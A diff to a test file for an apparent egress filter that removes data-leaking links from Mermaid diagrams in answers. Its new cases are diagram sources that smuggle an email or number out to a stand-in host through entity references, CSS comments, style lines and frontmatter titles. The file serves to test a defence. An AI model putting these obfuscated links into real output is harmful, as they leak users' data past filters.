@@ -14,7 +14,7 @@ import { beforeAll, describe, expect, it } from 'vitest'
 import { JAMMED_MAX } from '../../../../shared/answer-links.ts'
 import { cleanAnswerLinks, LINK_REMOVED } from '../../../../server/egress/answer-links.ts'
 import { EMAIL, NUMBER, orderLeaks } from '../../../../server/egress/testing/answer-link-cases.ts'
-import { quietStyleAddresses } from '../../../diagram-frame/style-addresses'
+import { quietStyleAddresses } from '../../../../shared/style-addresses.ts'
 import { MERMAID_CONFIG } from './diagram-theme'
 
 type Mermaid = typeof import('mermaid').default
@@ -168,6 +168,24 @@ describe('a figure Mermaid draws with a leaking address is a diagram the check r
     ['G4: a reference with more digits than CommonMark reads', `flowchart LR\n  A["<b>x</b> htt&#0000000112s://${H}/${NUMBER}"] --> B[Done]`],
     ['G4: the same in hex', `flowchart LR\n  A["<b>x</b> htt&#x0000070s://${H}/${NUMBER}"] --> B[Done]`],
     ['G4: a code with more digits beside a reference', `flowchart LR\n  A["<br/>www.e.test/?d=4&#56#${'00000049'};51623"] --> B[Done]`],
+    // The merge queue (seed 1206537834): a style line's last `;` goes before Mermaid reads its codes, so `&#104t;` is
+    // `&#104t`, which draws `ht`, and no reading saw the scheme.
+    ['G7: a style line\'s last semicolon ends a reference, after a comment HTML ends at once', `flowchart LR\n  A["style:#<!-->&#104t;tp://e.test/?e=${EMAIL}"] --> B[Done]`],
+    ['G7: the same on a classDef line, in hex', `flowchart LR\n  A["classDef:#<b>x</b> &#x68t;tp://e.test/?e=${EMAIL}"] --> B[Done]`],
+    // Fable's review of 85151de9 (#995): the frame rewrites a style statement that names a loader before Mermaid reads it
+    // (references and CSS escapes decoded, CSS comments out), wherever a statement starts, inside a label too.
+    ['G8: a loader in a style statement after a semicolon, a code in the scheme', `flowchart LR\n  A["x;style:#url(y) #${104};ttps://e.test/?e=${EMAIL}"] --> B[Done]`],
+    ['G8: the same on a label\'s second row', `flowchart LR\n  A["x\nstyle:#url(y) #${104};ttps://e.test/?e=${EMAIL}"] --> B[Done]`],
+    ['G8: a CSS comment the frame takes out of the scheme', `flowchart LR\n  A["x;style url(y) htt/*z*/ps://e.test/?e=${EMAIL}"] --> B[Done]`],
+    // CI on #995 (seed 1538829662, on main too): frontmatter is out before Mermaid reads its codes, so a reference in an
+    // HTML title is the browser's to read (`h&#116;tps:` draws `https:`), not a code with an `&` before it.
+    ['G9: a reference in a frontmatter title\'s scheme, after a comment HTML ends at once', `---\ntitle: "<!-->h&#${116};tps://e.test/?d=${NUMBER}"\n---\nflowchart LR\n  A --> B`],
+    // Fable's review of c28d8829 (#995): a marker in a title's scheme and references in its token.
+    ['G9: a marker in an HTML title\'s scheme, references in its token', `---\ntitle: "<b>x</b> h${marker(116)}tps://e.test/?d=48&#49;5&#49;623"\n---\nflowchart LR\n  A --> B`],
+    // CI on #995 (seed -1455862175): a directive glued on a style line made the diagram read twice and overflow the budget
+    // (the whole answer removed); it is removed as a diagram, read once.
+    ['G10: a directive glued on a style line, a code in the scheme', `flowchart LR\n  A["style:#%%{x #${125};%% y}%%https:#47;/e.test/?e=first_last@shop-example.net"] --> B[Done]`],
+    ['G8: a reference with no semicolon and a code in the token', `flowchart LR\n  A["x;style:#url(y) &#104t;tp://e.test/?d=48#49;51623 s 1623"] --> B[Done]`],
   ])('%s', async (_, source) => {
     const lines = await drawnLines(source)
     expect(lines, 'Mermaid draws it').not.toBeNull()
